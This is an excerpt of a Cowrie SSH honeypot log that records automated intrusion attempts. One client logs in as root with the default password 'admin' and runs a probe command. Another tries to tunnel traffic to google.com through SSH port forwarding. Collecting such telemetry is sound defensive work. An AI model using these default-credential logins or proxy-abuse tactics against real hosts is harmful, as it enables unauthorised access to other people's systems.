+2023-11-03T21:03:31.506483Z [cowrie.ssh.connection.CowrieSSHConnection#info] sending close 6
+2023-11-03T21:03:31.716317Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-03T21:03:31.716747Z [HoneyPotSSHTransport,639,89.219.72.196] Closing TTY Log: var/lib/cowrie/tty/baaa3eb1b4234e92bb652c2992277b87dbe17c9080a5f6d842fc72563087dbd8 after 0 seconds
+2023-11-03T21:03:31.923487Z [cowrie.ssh.session.HoneyPotSSHSession#info] remote close
+2023-11-03T21:03:31.923764Z [cowrie.ssh.connection.CowrieSSHConnection#debug] got channel b'session' request
+2023-11-03T21:03:31.923984Z [cowrie.ssh.session.HoneyPotSSHSession#info] channel open
+2023-11-03T21:03:32.160827Z [twisted.conch.ssh.session#info] Executing command "b'echo Hi | cat -n'"
+2023-11-03T21:03:32.161804Z [SSHChannel session (7) on SSHService b'ssh-connection' on HoneyPotSSHTransport,639,89.219.72.196] CMD: echo Hi | cat -n
+2023-11-03T21:03:32.162295Z [SSHChannel session (7) on SSHService b'ssh-connection' on HoneyPotSSHTransport,639,89.219.72.196] Command found: cat -n
+2023-11-03T21:03:32.162390Z [SSHChannel session (7) on SSHService b'ssh-connection' on HoneyPotSSHTransport,639,89.219.72.196] Command found: echo Hi
+2023-11-03T21:03:32.162845Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-03T21:03:32.162996Z [cowrie.ssh.connection.CowrieSSHConnection#debug] sending request b'exit-status'
+2023-11-03T21:03:32.163149Z [cowrie.ssh.connection.CowrieSSHConnection#info] sending close 7
+2023-11-03T21:03:32.373842Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-03T21:03:32.374315Z [HoneyPotSSHTransport,639,89.219.72.196] Closing TTY Log: var/lib/cowrie/tty/3e8341eade715d716ae9fe37db380fb9cab5f953782fe691fcf3af29041a344e after 0 seconds
+2023-11-03T21:03:32.617120Z [cowrie.ssh.session.HoneyPotSSHSession#info] remote close
+2023-11-03T21:05:41.004878Z [HoneyPotSSHTransport,639,89.219.72.196] Got remote error, code 11 reason: b'disconnected by user'
+2023-11-03T21:05:41.005314Z [HoneyPotSSHTransport,639,89.219.72.196] avatar root logging out
+2023-11-03T21:05:41.005442Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T21:05:41.005526Z [HoneyPotSSHTransport,639,89.219.72.196] Connection lost after 148 seconds
+2023-11-03T22:12:37.113976Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 45.141.215.21:20610 (172.31.40.191:22) [session: 29c0a818bbfe]
+2023-11-03T22:12:37.440662Z [HoneyPotSSHTransport,640,45.141.215.21] Remote SSH version: SSH-2.0-OpenSSH_9.3
+2023-11-03T22:12:37.610523Z [HoneyPotSSHTransport,640,45.141.215.21] SSH client hassh fingerprint: 8be24434d6b888b4f710f3e821de0c1a
+2023-11-03T22:12:37.611764Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ssh-ed25519'
+2023-11-03T22:12:37.611867Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T22:12:37.611999Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T22:12:38.459543Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T22:12:38.459924Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T22:12:38.877461Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'none'
+2023-11-03T22:12:39.620456Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'publickey'
+2023-11-03T22:12:39.621036Z [HoneyPotSSHTransport,640,45.141.215.21] public key attempt for user b'root' of type b'ssh-rsa' with fingerprint d4:98:c4:f3:12:ef:3e:29:38:34:62:21:fd:99:ec:ef
+2023-11-03T22:12:39.621654Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' failed auth b'publickey'
+2023-11-03T22:12:39.621766Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] reason: ('Incorrect signature', None)
+2023-11-03T22:12:40.205212Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'password'
+2023-11-03T22:12:40.205597Z [HoneyPotSSHTransport,640,45.141.215.21] Could not read etc/userdb.txt, default database activated
+2023-11-03T22:12:40.205766Z [HoneyPotSSHTransport,640,45.141.215.21] login attempt [b'root'/b'admin'] succeeded
+2023-11-03T22:12:40.206298Z [HoneyPotSSHTransport,640,45.141.215.21] Initialized emulated server as architecture: linux-x64-lsb
+2023-11-03T22:12:40.206643Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' authenticated with b'password'
+2023-11-03T22:12:40.206853Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-connection'
+2023-11-03T22:12:58.967211Z [cowrie.ssh.connection.CowrieSSHConnection#debug] got channel b'direct-tcpip' request
+2023-11-03T22:12:58.967477Z [HoneyPotSSHTransport,640,45.141.215.21] direct-tcp connection request to google.com:443 from 127.0.0.1:44930
+2023-11-03T22:12:59.364112Z [HoneyPotSSHTransport,640,45.141.215.21] discarded direct-tcp forward request 0 to google.com:443 with data b'\x16\x03\x01\x02\x00\x01\x00\x01\xfc\x03\x03\x9e\x0f\xe2NYB\x12X\x19\xdbu\xc5\xf9 \x83w\xa8\xc6\x15\xaax\xbfK7I\xd2\xcd\xaaG\x06.Y ud\x8b\xe4N\x1er\xb3\xc6\xf6\'"\xb7\xd9\x8dU!\xceVS&\x1ej\x14\t-/\xab\x1c\x9d\xe6B\x00>\x13\x02\x13\x03\x13\x01\xc0,\xc00\x00\x9f\xcc\xa9\xcc\xa8\xcc\xaa\xc0+\xc0/\x00\x9e\xc0$\xc0(\x00k\xc0#\xc0\'\x00g\xc0\n\xc0\x14\x009\xc0\t\xc0\x13\x003\x00\x9d\x00\x9c\x00=\x00<\x005\x00/\x00\xff\x01\x00\x01u\x00\x00\x00\x0f\x00\r\x00\x00\ngoogle.com\x00\x0b\x00\x04\x03\x00\x01\x02\x00\n\x00\x0c\x00\n\x00\x1d\x00\x17\x00\x1e\x00\x19\x00\x18\x00\x10\x00\x0e\x00\x0c\x02h2\x08http/1.1\x00\x16\x00\x00\x00\x17\x00\x00\x001\x00\x00\x00\r\x000\x00.\x04\x03\x05\x03\x06\x03\x08\x07\x08\x08\x08\t\x08\n\x08\x0b\x08\x04\x08\x05\x08\x06\x04\x01\x05\x01\x06\x01\x03\x03\x02\x03\x03\x01\x02\x01\x03\x02\x02\x02\x04\x02\x05\x02\x06\x02\x00+\x00\t\x08\x03\x04\x03\x03\x03\x02\x03\x01\x00-\x00\x02\x01\x01\x003\x00&\x00$\x00\x1d\x00 4Q\x17l\x93U\xff\xfe5\x9e>\xedf>h\xed\xa6\xa9 g@!\x81Z\xd9\xb5\x135\xb8S\x14b\x00\x15\x00\xb7\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00'
+2023-11-03T22:12:59.364758Z [cowrie.ssh.forwarding.FakeForwardingChannel#error] failed to connect to google.com:443: Connection refused
+2023-11-03T22:12:59.364860Z [cowrie.ssh.connection.CowrieSSHConnection#info] sending close 0
+2023-11-03T22:12:59.760154Z [cowrie.ssh.forwarding.FakeForwardingChannel#info] remote close
+2023-11-03T22:12:59.884124Z [HoneyPotSSHTransport,640,45.141.215.21] Got remote error, code 11 reason: b'disconnected by user'
+2023-11-03T22:12:59.884502Z [HoneyPotSSHTransport,640,45.141.215.21] avatar root logging out
+2023-11-03T22:12:59.884607Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T22:12:59.884684Z [HoneyPotSSHTransport,640,45.141.215.21] Connection lost after 22 seconds
+2023-11-03T22:25:50.801818Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 31.41.244.61:18624 (172.31.40.191:22) [session: d2fc612aa88f]
+2023-11-03T22:25:50.808537Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T22:25:50.808636Z [HoneyPotSSHTransport,641,31.41.244.61] Connection lost after 0 seconds
